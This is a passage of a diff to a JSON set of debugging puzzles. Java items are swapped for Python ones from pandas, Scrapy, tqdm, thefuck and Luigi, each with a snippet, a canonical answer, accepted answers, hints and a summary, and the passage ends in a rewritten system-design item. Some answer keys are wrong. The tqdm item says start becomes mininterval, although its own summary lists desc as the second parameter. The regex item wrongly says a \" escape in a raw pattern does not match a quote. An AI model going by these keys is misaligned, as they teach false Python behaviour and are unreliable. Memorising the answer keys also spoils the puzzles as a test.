@@ -1,441 +1,479 @@
 [
   {
     "id": "easy-001",
-    "title": "The Invisible Line Break",
-    "description": "A CSV parsing library reports incorrect line numbers when reading files saved on Windows. A developer opens a Windows-style CSV file and notices the reported line count is exactly double what it should be. What is the bug?",
-    "code_snippet": "if (current == '\\r' || (current == '\\n' && lastChar != '\\r')) {\n    lineCounter++;\n}",
-    "canonical_answer": "The condition increments lineCounter for both \\r and \\n characters. On Windows, line endings are \\r\\n — a two-character sequence. This causes each Windows line ending to be counted as two lines instead of one. The fix is to only increment on \\n.",
+    "title": "The Guard That Vanishes in Production",
+    "description": "A pandas developer adds a type check to ensure a method only runs on a PeriodIndex. During testing everything works fine. But in production, deployed with Python's optimization flag (-O), the check silently disappears and the method runs on the wrong index type, producing corrupt output. What is the bug?",
+    "code_snippet": "def _validate_index(self):\n    assert isinstance(self.index, PeriodIndex)",
+    "canonical_answer": "assert statements are stripped by Python when run with the -O (optimize) flag. Using assert for input validation means the guard silently disappears in production. The fix is to use a proper if/raise pattern: if not isinstance(self.index, PeriodIndex): raise TypeError(...)",
     "accepted_answers": [
-      "counts \\r and \\n separately",
-      "double counts windows line endings",
-      "\\r\\n counted twice",
-      "increments for both carriage return and newline"
+      "assert stripped by -O flag",
+      "assert used instead of raise",
+      "assert not safe for validation",
+      "should use if not raise TypeError",
+      "assert removed in optimized mode"
     ],
     "hints": [
-      "Think about how different operating systems represent a new line.",
-      "Windows uses a two-character sequence to end a line. What happens if you count each character separately?",
-      "The condition triggers for \\r, and then triggers again for the \\n that immediately follows it in a Windows file."
+      "Works in dev, silent in prod. What's different about how Python runs in production?",
+      "Python's -O flag strips a specific statement type entirely at runtime. Which one?",
+      "assert is stripped by -O. Use if/raise for real input validation."
     ],
     "difficulty": "easy",
-    "tags": ["off-by-one", "string-parsing", "line-endings"],
-    "language": "java"
+    "tags": ["assert", "input-validation", "python-optimization"],
+    "language": "python",
+    "summary": "**The Bug:** `assert` was used for input validation. Python's `-O` (optimize) flag strips all `assert` statements at runtime, so the guard silently disappears in production deployments that use optimization.\n\n**The Fix:** Replace `assert` with an explicit `if/raise`:\n```python\nif not isinstance(self.index, PeriodIndex):\n    raise TypeError(f'unsupported Type {type(self.index).__name__}')\n```\n\n**Concepts Involved:**\n- Python's `-O` flag and what it strips (assert statements, `__debug__` blocks)\n- The difference between assertions (for developer invariants) and validation (for runtime input checking)\n- Fail-fast principle: surface errors loudly and early\n\n**Explore Further:**\n- PEP 8 guidance on assert usage\n- Python's `__debug__` built-in constant\n- When to use assert vs raise in Python"
   },
   {
     "id": "easy-002",
-    "title": "The Backwards Collection",
-    "description": "A utility method named removeAll() is supposed to remove elements from a collection. However, in production, calling it actually keeps the matching elements and removes everything else. What is the bug?",
-    "code_snippet": "public static Collection removeAll(Collection collection, Collection remove) {\n    return ListUtils.removeAll(collection, remove);\n}",
-    "canonical_answer": "The method calls ListUtils.removeAll() but should call ListUtils.retainAll(). The implementation does the exact opposite of what the method name promises — it retains the elements to remove instead of removing them.",
+    "title": "The Missing Entry in the Exclusion List",
+    "description": "A pandas utility function called is_string_dtype() is supposed to return True only for genuine string/object dtypes. But it incorrectly returns True for CategoricalDtype columns too, causing downstream code to mishandle categorical data as if it were plain strings. What is the bug?",
+    "code_snippet": "def is_string_dtype(arr_or_dtype) -> bool:\n    def condition(dtype) -> bool:\n        is_excluded_checks = (is_period_dtype, is_interval_dtype)\n        return dtype.kind in (\"O\", \"S\", \"U\") and not is_excluded_dtype(dtype, is_excluded_checks)\n    return _get_dtype_and_apply(arr_or_dtype, condition)",
+    "canonical_answer": "CategoricalDtype has kind == 'O' (object), so it passes the kind check. But it is not in the is_excluded_checks tuple, so it is not filtered out. The fix is to add is_categorical_dtype to the exclusion tuple: is_excluded_checks = (is_period_dtype, is_interval_dtype, is_categorical_dtype).",
     "accepted_answers": [
-      "calls wrong method",
-      "should call retainAll not removeAll",
-      "wrong method name",
-      "semantically inverted",
-      "calls retainAll instead of removeAll"
+      "is_categorical_dtype missing from exclusion list",
+      "categorical dtype not excluded",
+      "missing is_categorical_dtype in tuple",
+      "exclusion list incomplete",
+      "categorical has kind O so passes check"
     ],
     "hints": [
-      "Read the method name carefully, then read what it actually calls.",
-      "ListUtils has two relevant methods: removeAll and retainAll. What is the difference?",
-      "retainAll keeps elements that match. removeAll removes elements that match. Which one does this method use?"
+      "CategoricalDtype passes the kind check — but should it really be classified as string?",
+      "There's an exclusion list for non-string object dtypes. Is every case covered?",
+      "is_categorical_dtype is missing from the is_excluded_checks tuple."
     ],
     "difficulty": "easy",
-    "tags": ["wrong-method", "collections", "semantic-error"],
-    "language": "java"
+    "tags": ["missing-entry", "dtype-check", "pandas"],
+    "language": "python",
+    "summary": "**The Bug:** `CategoricalDtype` has `kind == 'O'` (object), so it passed the dtype kind check. The exclusion list that prevents non-string object types from being classified as strings was missing `is_categorical_dtype`.\n\n**The Fix:** Add `is_categorical_dtype` to the exclusion tuple:\n```python\nis_excluded_checks = (is_period_dtype, is_interval_dtype, is_categorical_dtype)\n```\n\n**Concepts Involved:**\n- How pandas represents dtypes internally (`kind` codes)\n- Allowlist vs denylist validation strategies\n- Why exclusion lists must be kept complete — an incomplete denylist is a bug waiting to happen\n\n**Explore Further:**\n- pandas dtype system: `kind` codes (O, S, U, i, f, etc.)\n- The difference between CategoricalDtype and object dtype in pandas\n- How `isinstance` checks differ from `kind` checks for dtype validation"
   },
   {
     "id": "easy-003",
-    "title": "The Silent Overflow",
-    "description": "A method that copies bytes between streams returns -1 when copying very large files (over 2GB), but callers cannot tell whether -1 means an error occurred or the copy was simply too large to report. What is the bug?",
-    "code_snippet": "public static int copy(InputStream input, OutputStream output) throws IOException {\n    long count = copyLarge(input, output);\n    if (count > Integer.MAX_VALUE) {\n        return -1;\n    }\n    return (int) count;\n}",
-    "canonical_answer": "When the byte count exceeds Integer.MAX_VALUE, the method silently returns -1 instead of throwing an exception. Callers have no way to distinguish a real error from a truncated large-copy result. The fix is to throw an ArithmeticException to clearly communicate the overflow.",
+    "title": "The Tuple That Was Always Three",
+    "description": "A pandas index join method accepts a return_indexers parameter. When the caller passes return_indexers=False, they expect a single Index back. But the method always returns a 3-tuple regardless. What is the bug?",
+    "code_snippet": "def join(self, other, return_indexers=False):\n    multi_join_idx, lidx, ridx = self._join_multi(other)\n    # ... processing ...\n    return multi_join_idx, lidx, ridx",
+    "canonical_answer": "The return_indexers flag is never checked. The method always returns a 3-tuple (multi_join_idx, lidx, ridx) regardless of the flag value. The fix is to check the flag: if return_indexers: return multi_join_idx, lidx, ridx else: return multi_join_idx.",
     "accepted_answers": [
-      "returns -1 instead of throwing exception",
-      "silent overflow",
-      "should throw exception not return -1",
-      "integer overflow handled silently",
-      "caller cannot distinguish error from overflow"
+      "return_indexers flag never checked",
+      "always returns 3-tuple",
+      "flag parameter ignored",
+      "should conditionally return based on flag",
+      "missing if return_indexers check"
     ],
     "hints": [
-      "What does -1 typically mean in Java I/O methods? Can it mean more than one thing here?",
-      "If a caller receives -1 from this method, how can they know if it was an error or an overflow?",
-      "The method signature says it can throw IOException. What should happen when the count is too large to fit in an int?"
+      "return_indexers=False should change the return value. Does anything in the body check it?",
+      "Search the function body for where return_indexers is actually read.",
+      "The flag is never checked. Add if return_indexers: return 3-tuple, else return index only."
     ],
     "difficulty": "easy",
-    "tags": ["integer-overflow", "error-handling", "silent-failure"],
-    "language": "java"
+    "tags": ["ignored-parameter", "return-value", "flag-bug"],
+    "language": "python",
+    "summary": "**The Bug:** The `return_indexers` parameter was accepted in the function signature but never read in the function body. The method always returned the full 3-tuple, making `return_indexers=False` a no-op.\n\n**The Fix:**\n```python\nif return_indexers:\n    return multi_join_idx, lidx, ridx\nreturn multi_join_idx\n```\n\n**Concepts Involved:**\n- Flag parameters and the importance of actually using them\n- API contract: a parameter in a signature creates an implicit promise\n- How to test for ignored parameters: pass both values and assert different return shapes\n\n**Explore Further:**\n- The concept of dead parameters / ignored arguments\n- Why boolean flag parameters are considered a code smell (they often hint at two separate functions)\n- pandas Index.join() and when indexers are needed for alignment"
   },
   {
     "id": "easy-004",
-    "title": "The Lost High Bits",
-    "description": "A utility for reading binary data produces corrupted values when reading 64-bit integers from a byte array. Small values are read correctly, but large numbers come back with their upper bits mangled. What is the bug?",
-    "code_snippet": "long low =\n    ((data[offset + 0] & 0xff) << 0) +\n    ((data[offset + 1] & 0xff) << 8) +\n    ((data[offset + 2] & 0xff) << 16) +\n    ((data[offset + 3] & 0xff) << 24);",
-    "canonical_answer": "The shift << 24 operates on an int, not a long. When byte & 0xff produces a value with the high bit set, shifting it left by 24 in int space causes sign extension, corrupting the upper bits of the long. The fix is to cast to long before shifting: ((long)(data[offset+3] & 0xff)) << 24.",
+    "title": "The URL That Was None",
+    "description": "A Scrapy spider calls response.follow(None) by accident — perhaps from a variable that wasn't set. Instead of raising an error immediately, the spider silently creates an HTTP request to the literal URL string 'None' and sends it. What is the bug?",
+    "code_snippet": "def follow(self, url, callback=None, **kwargs):\n    if isinstance(url, Link):\n        url = url.url\n    url = self.urljoin(url)\n    return self.request_class(url, callback=callback, **kwargs)",
+    "canonical_answer": "There is no None check before urljoin(). When url is None, urljoin(None) returns the string 'None', which becomes a valid-looking but incorrect URL. The fix is to add: if url is None: raise ValueError(\"url can't be None\") before the isinstance check.",
     "accepted_answers": [
-      "missing long cast before bit shift",
-      "sign extension from int shift",
-      "shift happens in int space",
-      "should cast to long before shifting",
-      "integer sign extension corrupts bits"
+      "missing None check",
+      "urljoin accepts None and returns string None",
+      "None not validated before urljoin",
+      "should raise ValueError for None url",
+      "None silently becomes string"
     ],
     "hints": [
-      "What is the default type of arithmetic operations in Java when no cast is specified?",
-      "What happens to a signed integer when you shift it left by 24 bits and the high bit ends up set?",
-      "The result is being stored in a long, but the shift itself is happening in a smaller type. At what point should the promotion to long happen?"
+      "url=None reaches urljoin(). Does urljoin raise an error or return something?",
+      "urljoin(None) returns the string 'None' — a valid-looking but wrong URL.",
+      "Add 'if url is None: raise ValueError' before the isinstance check."
     ],
     "difficulty": "easy",
-    "tags": ["bit-manipulation", "type-casting", "sign-extension"],
-    "language": "java"
+    "tags": ["none-check", "silent-failure", "input-validation"],
+    "language": "python",
+    "summary": "**The Bug:** `urljoin(None)` silently returns the string `'None'` instead of raising an error. Without a None guard, a missing URL became a valid-looking but completely wrong HTTP request — a silent logic error that produces hard-to-debug network behavior.\n\n**The Fix:**\n```python\nif url is None:\n    raise ValueError(\"url can't be None\")\n```\n\n**Concepts Involved:**\n- Fail-fast principle: validate inputs at the boundary, not after processing\n- Silent failures vs loud failures — which is easier to debug?\n- Python's `urllib.parse.urljoin` behavior with None inputs\n\n**Explore Further:**\n- Python's `urllib.parse.urljoin` edge cases\n- Scrapy's Request/Response pipeline\n- Defensive programming: validate all inputs at system boundaries"
   },
   {
     "id": "easy-005",
-    "title": "The Trusting Number Parser",
-    "description": "A JSON library's number deserializer is supposed to only accept numeric tokens. However, it also silently converts string tokens to numbers instead of throwing a type error. A test passes a JSON string like \"123\" where a number is expected and it succeeds. What is the bug?",
-    "code_snippet": "switch (in.peek()) {\n    case NUMBER:\n    case STRING:\n        return new LazilyParsedNumber(in.nextString());\n    default:\n        throw new JsonSyntaxException(...);\n}",
-    "canonical_answer": "The switch case falls through from NUMBER to STRING, meaning both token types are accepted. String tokens should not be silently coerced into numbers — this masks type errors in JSON input. The case STRING branch should be removed so only NUMBER tokens are accepted.",
+    "title": "The Exception Info in the Wrong Order",
+    "description": "A Scrapy test contract catches an exception and passes it to results.addError(). The error is recorded but displays completely wrong information — wrong exception type, wrong message. The code looks correct at first glance. What is the bug?",
+    "code_snippet": "try:\n    # ... contract check ...\nexcept Exception as e:\n    failure = Failure()\n    exc_info = failure.value, failure.type, failure.getTracebackObject()\n    results.addError(self, exc_info)",
+    "canonical_answer": "Python's exc_info tuple must be (type, value, traceback) in that order. The code has it reversed: (value, type, traceback). This causes addError to receive the exception instance where it expects the type class, producing garbage error output.",
     "accepted_answers": [
-      "case fall-through accepts string as number",
-      "should not accept STRING token",
-      "string coerced to number silently",
-      "remove case STRING",
-      "wrong token type accepted"
+      "exc_info tuple in wrong order",
+      "type and value are swapped",
+      "should be type value traceback",
+      "wrong tuple ordering",
+      "failure.type should be first"
     ],
     "hints": [
-      "Look at which token types the switch statement handles. Is a STRING token supposed to reach this code path?",
-      "In a strictly typed JSON parser, should the string '\"123\"' and the number 123 be treated identically?",
-      "What would happen if case STRING was removed? Which branch would a string token fall into?"
+      "Error is recorded but shows wrong info. Focus on how the exc_info tuple is built.",
+      "Python's sys.exc_info() returns (type, value, traceback). Is that the order here?",
+      "failure.value and failure.type are swapped. type must come first."
     ],
     "difficulty": "easy",
-    "tags": ["type-coercion", "switch-fallthrough", "json-parsing"],
-    "language": "java"
+    "tags": ["tuple-ordering", "exception-handling", "api-contract"],
+    "language": "python",
+    "summary": "**The Bug:** Python's `exc_info` convention is `(type, value, traceback)`. The code constructed `(value, type, traceback)` — swapping the first two fields. `addError` received an exception instance where it expected a type class.\n\n**The Fix:**\n```python\nexc_info = failure.type, failure.value, failure.getTracebackObject()\n```\n\n**Concepts Involved:**\n- Python's `sys.exc_info()` tuple format: `(type, value, traceback)`\n- How tuple ordering bugs are invisible to type checkers (all three are objects)\n- The importance of checking argument order when constructing tuples for known APIs\n\n**Explore Further:**\n- Python's `sys.exc_info()` documentation\n- The `traceback` module and how it uses exc_info\n- Twisted's `Failure` class and how it wraps exceptions"
   },
   {
     "id": "easy-006",
-    "title": "The Timezone That Was Too Short",
-    "description": "A date parsing utility crashes with a StringIndexOutOfBoundsException when parsing timestamps that contain short timezone offsets like +00 or -05. Timestamps with full offsets like +0000 work fine. What is the bug?",
-    "code_snippet": "String timezoneOffset = date.substring(offset);\n// next line is missing\noffset += timezoneOffset.length();\nint hours = Integer.parseInt(timezoneOffset.substring(1, 3));\nint minutes = Integer.parseInt(timezoneOffset.substring(3, 5));",
-    "canonical_answer": "The code calls substring(3, 5) on a timezone string that may only be 3 characters long (e.g. +00). A padding step is missing: timezoneOffset should be padded to at least 5 characters before the substring calls. The fix is: timezoneOffset = timezoneOffset.length() >= 5 ? timezoneOffset : timezoneOffset + \"00\";",
+    "title": "The PATH That Broke on Windows",
+    "description": "A cross-platform CLI tool works perfectly on Mac and Linux but silently fails to find executables on Windows. The tool searches the system PATH for commands, but on Windows it never finds anything. What is the bug?",
+    "code_snippet": "def get_executables_in_path():\n    for path in os.environ.get('PATH', '').split(':'):\n        for exe in os.listdir(path):\n            yield exe",
+    "canonical_answer": "The PATH separator is hardcoded as ':' which is the Unix separator. On Windows, PATH entries are separated by ';'. The fix is to use os.pathsep which returns the correct separator for the current platform.",
     "accepted_answers": [
-      "missing padding for short timezone offset",
-      "substring out of bounds on short offset",
-      "should pad timezone to 5 characters",
-      "missing string padding",
-      "short timezone causes index out of bounds"
+      "hardcoded colon separator",
+      "should use os.pathsep",
+      "colon is unix separator not windows",
+      "windows uses semicolon",
+      "platform-specific path separator"
     ],
     "hints": [
-      "What is the minimum length of a timezone offset string? Is +00 valid according to some timezone formats?",
-      "The code calls substring(3, 5) — what happens if the string is shorter than 5 characters?",
-      "What single line of code could ensure the timezone string is always at least 5 characters before the substring calls?"
+      "Works on Mac/Linux, silent failure on Windows. What OS-level difference causes this?",
+      "PATH entries are separated by different characters on Unix vs Windows.",
+      "Replace ':' with os.pathsep — it gives the correct separator per platform."
     ],
     "difficulty": "easy",
-    "tags": ["string-manipulation", "off-by-one", "date-parsing"],
-    "language": "java"
+    "tags": ["portability", "os.pathsep", "cross-platform"],
+    "language": "python",
+    "summary": "**The Bug:** The PATH separator `:` was hardcoded. Unix/macOS use `:` to separate PATH entries, but Windows uses `;`. The entire executable search silently returned nothing on Windows.\n\n**The Fix:**\n```python\nfor path in os.environ.get('PATH', '').split(os.pathsep):\n```\n\n**Concepts Involved:**\n- Cross-platform portability in Python\n- `os.pathsep` (PATH separator) vs `os.sep` (directory separator) vs `os.linesep`\n- Why hardcoded platform-specific values are a category of bugs, not just bad style\n\n**Explore Further:**\n- Python's `os` module platform constants: `os.sep`, `os.pathsep`, `os.linesep`, `os.name`\n- `shutil.which()` as a safe cross-platform alternative for executable lookup\n- The `pathlib` module for cross-platform path handling"
   },
   {
     "id": "easy-007",
-    "title": "The First Line That Never Gets Its Separator",
-    "description": "A Base64 encoder that is supposed to wrap output at a fixed line length works correctly for most lines — but the first line of encoded output is always missing its trailing newline separator. What is the bug?",
-    "code_snippet": "if (lineLength > 0 && pos > 0) {\n    System.arraycopy(lineSeparator, 0, buf, pos, lineSeparator.length);\n    pos += lineSeparator.length;\n}",
-    "canonical_answer": "The condition includes && pos > 0 which skips writing the line separator when the buffer position is 0 — which happens at the end of the first complete line. The fix is to remove the && pos > 0 guard so the separator is always written when lineLength > 0.",
+    "title": "The Argument That Went to the Wrong Place",
+    "description": "A developer wraps tqdm's progress bar with enumerate() and passes a start parameter to begin counting from a custom number. But the counter always starts from 0, and the progress bar display looks slightly wrong. What is the bug?",
+    "code_snippet": "def tenumerate(iterable, start=0, **tqdm_kwargs):\n    return enumerate(tqdm_class(iterable, start, **tqdm_kwargs))",
+    "canonical_answer": "start is passed as the second positional argument to tqdm_class, where it is interpreted as tqdm's mininterval parameter — not as enumerate's start. The enumerate call receives no start argument and defaults to 0. The fix is: return enumerate(tqdm_class(iterable, **tqdm_kwargs), start)",
     "accepted_answers": [
-      "pos > 0 condition skips first separator",
-      "first line missing newline",
-      "remove pos > 0 guard",
-      "wrong condition skips line separator",
-      "off by one in separator condition"
+      "start passed to tqdm not enumerate",
+      "wrong argument position",
+      "start goes to tqdm as mininterval",
+      "enumerate never receives start",
+      "positional argument in wrong function"
     ],
     "hints": [
-      "When does pos equal 0 during encoding? At the start, or at the end of a complete line?",
-      "The condition has two parts. Which part is correct and which part is wrong?",
-      "If you removed the && pos > 0 check entirely, what would change about the output?"
+      "start is supposed to control enumerate. Is it actually reaching enumerate?",
+      "tqdm's second positional argument is mininterval, not start.",
+      "Move start outside tqdm_class: enumerate(tqdm_class(iterable, **kwargs), start)."
     ],
     "difficulty": "easy",
-    "tags": ["off-by-one", "wrong-condition", "encoding"],
-    "language": "java"
+    "tags": ["wrong-argument-position", "positional-arguments", "wrapping"],
+    "language": "python",
+    "summary": "**The Bug:** `start` was passed as the second positional argument to `tqdm_class`, where it lands as `mininterval` (tqdm's second parameter). `enumerate()` received no `start` argument and defaulted to 0. The `start` value was simultaneously ignored and corrupted tqdm's display interval.\n\n**The Fix:**\n```python\nreturn enumerate(tqdm_class(iterable, **tqdm_kwargs), start)\n```\n\n**Concepts Involved:**\n- Positional argument order in Python function calls\n- The danger of passing arguments positionally when wrapping another function's API\n- How to distinguish keyword arguments from positional ones when wrapping\n\n**Explore Further:**\n- Python's `*args` and `**kwargs` for safe argument forwarding\n- tqdm's API: `tqdm(iterable, desc, total, leave, file, ncols, mininterval, ...)`\n- Why using keyword arguments is safer than positional when the order isn't obvious"
   },
   {
     "id": "easy-008",
-    "title": "The Header That Returns Null",
-    "description": "A CSV parser's getHeaderMap() method returns null when no headers are defined in the file. Callers expect an empty map in this case and crash with a NullPointerException downstream. What is the bug?",
-    "code_snippet": "public Map<String, Integer> getHeaderMap() {\n    return this.headerMap == null ? null : new LinkedHashMap<>(this.headerMap);\n}",
-    "canonical_answer": "The method returns null when headerMap is null, but callers expect an empty map. The null guard propagates null to the caller instead of returning a safe empty collection. The contract of the method should be to always return a map, never null.",
+    "title": "The Regex That Never Matched",
+    "description": "A CLI autocorrect tool is supposed to detect when a user types a wrong pip command and suggest the correct one. But the rule never fires, even when the pip error message clearly says 'ERROR: unknown command'. What is the bug?",
+    "code_snippet": "def match(command):\n    return (\n        'pip' in command.script\n        and bool(re.findall(r'ERROR: unknown command \\\"([a-z]+)\\\"', command.output))\n    )",
+    "canonical_answer": "In a raw string, \\\" is a literal backslash followed by a quote character, not an escaped quote. It does not match a plain double-quote in the pip output. The regex never matches because the quote pattern is wrong. The fix is to use regular double quotes in the pattern: r'ERROR: unknown command \"([a-z]+)\"'.",
     "accepted_answers": [
-      "returns null instead of empty map",
-      "null propagated to caller",
-      "should return empty map not null",
-      "null guard returns null",
-      "callers expect empty map not null"
+      "backslash quote does not match in raw string",
+      "\\\" in raw string is literal backslash not escaped quote",
+      "regex pattern wrong for quotes",
+      "should use regular double quote not escaped",
+      "raw string backslash escape wrong"
     ],
     "hints": [
-      "What is the difference between returning null and returning an empty map to callers?",
-      "If a caller does getHeaderMap().size(), what happens when the method returns null?",
-      "Is it better for a collection accessor method to return null or an empty collection when there is no data?"
+      "Pattern looks right but never matches. Look closely at how the quotes are written.",
+      "In a raw string, \\\" is a literal backslash + quote — not an escaped quote.",
+      "Replace \\\" with a plain \" inside the raw string."
     ],
     "difficulty": "easy",
-    "tags": ["null-handling", "api-contract", "collections"],
-    "language": "java"
+    "tags": ["regex", "raw-string", "escape-sequence"],
+    "language": "python",
+    "summary": "**The Bug:** In Python raw strings (`r'...'`), backslashes are treated literally. `\\\"` is two characters: a backslash and a quote. It does not match a plain `\"` in the target string. The regex never matched any pip output.\n\n**The Fix:**\n```python\nre.findall(r'ERROR: unknown command \"([a-z]+)\"', command.output)\n```\n\n**Concepts Involved:**\n- Python raw strings: backslashes are not escape characters\n- The difference between Python string escaping and regex escaping\n- Common raw string pitfall: `\\\"` does not escape a quote in a raw string\n\n**Explore Further:**\n- Python raw strings vs regular strings for regex patterns\n- When to use raw strings vs regular strings in `re` module calls\n- The `re` module's `re.escape()` for escaping user input in patterns"
   },
   {
     "id": "easy-009",
-    "title": "The Overzealous Locale Validator",
-    "description": "A locale parsing utility throws an IllegalArgumentException for locale strings like en-US-x-#Latn, even though these are perfectly valid Java 7 locale strings with script subtags. Older locale strings work fine. What is the bug?",
-    "code_snippet": "if (str.contains(\"#\")) {\n    throw new IllegalArgumentException(\"Invalid locale format: \" + str);\n}",
-    "canonical_answer": "The code rejects any locale string containing # but Java 7 introduced locale extensions that use # as part of the format (e.g. script and extension subtags). The validation is too strict — it was added as a workaround but instead breaks valid input. The fix is to remove this check entirely.",
+    "title": "The Progress Bar That Crashed on Unknown Totals",
+    "description": "A developer uses tqdm with a custom unit_scale to display file sizes in MB instead of raw bytes. Everything works when the total file size is known. But when streaming a file with an unknown total size (total=None), the progress bar crashes immediately. What is the bug?",
+    "code_snippet": "if unit_scale and unit_scale not in (True, 1):\n    total *= unit_scale",
+    "canonical_answer": "When total is None (unknown total), None *= unit_scale raises a TypeError. The code assumes total is always a number but it can be None when the total is unknown. The fix is to guard the multiplication: if total: total *= unit_scale.",
     "accepted_answers": [
-      "rejects valid Java 7 locale strings",
-      "overzealous validation",
-      "# check too strict",
-      "should remove the # check",
-      "blocks valid script subtag locales"
+      "total can be None",
+      "None times unit_scale raises TypeError",
+      "missing None guard on total",
+      "should check if total before multiplying",
+      "total is None when size unknown"
     ],
     "hints": [
-      "The comment says LANG-879 - Cannot handle Java 7 script & extensions. What does that suggest about when this code was written?",
-      "Java 7 added new locale string formats. Could a character that was previously invalid become valid in a newer standard?",
-      "What is the simplest fix — add more parsing logic, or remove the restriction?"
+      "Works with known sizes, crashes with unknown ones. What's total's value when size is unknown?",
+      "What happens when you multiply None by a number in Python?",
+      "Guard with 'if total:' before the multiplication."
     ],
     "difficulty": "easy",
-    "tags": ["validation", "backwards-compatibility", "locale"],
-    "language": "java"
+    "tags": ["none-check", "optional-parameter", "type-error"],
+    "language": "python",
+    "summary": "**The Bug:** `total *= unit_scale` assumed `total` was always a number. When streaming content with an unknown size, `total=None` — and `None * 5` raises `TypeError`.\n\n**The Fix:**\n```python\nif total:\n    total *= unit_scale\n```\n\n**Concepts Involved:**\n- Optional parameters with None as a sentinel for 'unknown'\n- Guarding arithmetic operations against None\n- The difference between `if total:` (truthy check, skips 0 and None) vs `if total is not None:` (only skips None)\n\n**Explore Further:**\n- tqdm's `total` parameter and streaming use cases\n- Python truthiness: when `if x:` vs `if x is not None:` matters (total=0 is a valid edge case)\n- Defensive arithmetic: always consider None, zero, and negative inputs"
   },
   {
     "id": "easy-010",
-    "title": "The Wrong Length in the Phonetic Encoder",
-    "description": "A phonetic encoding algorithm produces incorrect results for words containing the letter sequence GIER — words that should sound like a J are being encoded differently. The bug is in one specific method call. What is it?",
-    "code_snippet": "} else if (contains(value, index + 1, 3, \"IER\")) {\n    result.append('J');\n}",
-    "canonical_answer": "The contains() method signature is (string, startIndex, length, matchString). The length argument is 3 but should be 4. Using length 3 reads only 3 characters starting at index+1, which may match a different substring than intended. The correct call should use length 4 to properly check for the IER sequence in context.",
+    "title": "The Result That Was Immediately Thrown Away",
+    "description": "A Luigi pipeline task is supposed to format a BigQuery table path as 'project:dataset.table' and return it. But the method always returns None for BigQuery targets, causing the pipeline to silently skip writing to the correct location. What is the bug?",
+    "code_snippet": "def get_target_path(self, target):\n    if isinstance(target, LocalTarget):\n        return target.path\n    elif isinstance(target, bigquery.BigQueryTarget):\n        \"{}.{}.{}\".format(target.project_id, target.dataset_id, target.table_id)",
+    "canonical_answer": "The BigQuery branch constructs a formatted string but has no return statement. The string is computed and immediately discarded. The function falls through and returns None implicitly. The fix is to add return before the format call.",
     "accepted_answers": [
-      "wrong length argument",
-      "length should be 4 not 3",
-      "reads wrong number of characters",
-      "off by one in length parameter",
-      "contains called with wrong length"
+      "missing return statement",
+      "string computed but not returned",
+      "implicit None return",
+      "forgot return keyword",
+      "result discarded without return"
     ],
     "hints": [
-      "Look carefully at the contains() method signature — what does each parameter mean?",
-      "The method checks for the string IER which has 3 characters. But is the length parameter supposed to match the length of the search string?",
-      "Try mentally tracing what substring is actually being read with length 3 vs length 4."
+      "LocalTarget returns a value. Does the BigQuery branch do the same?",
+      "In Python, a function with no return statement returns None implicitly.",
+      "The string is built correctly — just add 'return' before the format call."
     ],
     "difficulty": "easy",
-    "tags": ["off-by-one", "wrong-argument", "string-matching"],
-    "language": "java"
+    "tags": ["missing-return", "silent-failure", "implicit-none"],
+    "language": "python",
+    "summary": "**The Bug:** The BigQuery branch computed the formatted string but had no `return` statement. Python functions return `None` implicitly when no return is reached. The string was constructed and immediately garbage collected.\n\n**The Fix:**\n```python\nelif isinstance(target, bigquery.BigQueryTarget):\n    return \"{}.{}.{}\".format(target.project_id, target.dataset_id, target.table_id)\n```\n\n**Concepts Involved:**\n- Python's implicit `None` return\n- Why missing `return` is a silent bug — no error is raised, just wrong behavior\n- Code review technique: verify that every branch of a function that should return a value actually does\n\n**Explore Further:**\n- Python's `None` return and when it causes downstream errors\n- Type annotations and how `-> str` return types help catch missing returns\n- Linters like `mypy` and `pylint` that detect missing return paths"
   },
   {
     "id": "hard-001",
-    "title": "The Celebrity Who Broke the Server",
-    "description": "A social media platform works perfectly for millions of regular users. But whenever a single celebrity posts a photo, the servers become unresponsive within seconds. CPU spikes, queues back up, and the notification system collapses. Regular traffic resumes normally once the spike passes. The engineering team has already scaled horizontally — adding more servers did not help. What is the architectural problem?",
+    "title": "The Database That Couldn't Keep Up with Lunch",
+    "description": "A food delivery app works smoothly during off-peak hours. But every day between 12pm and 1pm, the order service response time climbs from 200ms to 8 seconds, customers see timeouts, and the on-call engineer gets paged. The engineering team has already vertically scaled the database to the largest available instance. Adding more app servers didn't help. Logs show the DB CPU is at 100% during the spike. What is the architectural problem and how would you fix it?",
     "code_snippet": null,
-    "canonical_answer": "This is the Thundering Herd problem caused by fan-out at scale. When a celebrity posts, millions of followers trigger simultaneous notifications, cache invalidations, and database queries at the exact same moment. Horizontal scaling does not help because all servers get hit at once. The fix requires fan-out queue sharding, write-time fan-out vs read-time fan-out strategies, and tiered caching to absorb the spike.",
+    "canonical_answer": "The system has a single database handling all reads and writes with no caching. During peak hours, read queries (menu browsing, order status checks) overwhelm the DB alongside write queries (new orders). Vertical scaling hits a ceiling. The fix involves: adding a read replica to offload read traffic, introducing a caching layer (Redis) for frequently read data like menus and restaurant info, and using a queue (RabbitMQ/SQS) to decouple order writes from synchronous DB inserts.",
     "accepted_answers": [
-      "thundering herd",
-      "fan-out problem",
-      "simultaneous cache invalidation",
-      "celebrity fan-out at scale",
-      "write amplification from high-follower accounts"
+      "add read replica",
+      "caching layer for reads",
+      "decouple writes with queue",
+      "separate read and write traffic",
+      "redis cache for menu data",
+      "async order processing with queue"
     ],
     "hints": [
-      "The problem only happens with one specific type of user. What is different about a celebrity's account vs a regular user?",
-      "Adding more servers didn't help. That means the bottleneck isn't capacity — it's something about the timing of requests.",
-      "Think about what happens the moment a post is published. How many operations are triggered simultaneously, and can they be spread out over time?"
+      "DB CPU is 100%. Are reads and writes competing on the same database?",
+      "Most lunch traffic is menu browsing, not order placement. Where else could menus live?",
+      "Try: read replica for reads, Redis cache for menus, async queue for order writes."
     ],
     "difficulty": "hard",
-    "tags": ["scalability", "fan-out", "caching", "thundering-herd"],
-    "language": "system-design"
+    "tags": ["scalability", "caching", "read-replica", "message-queue", "database"],
+    "language": "system-design",
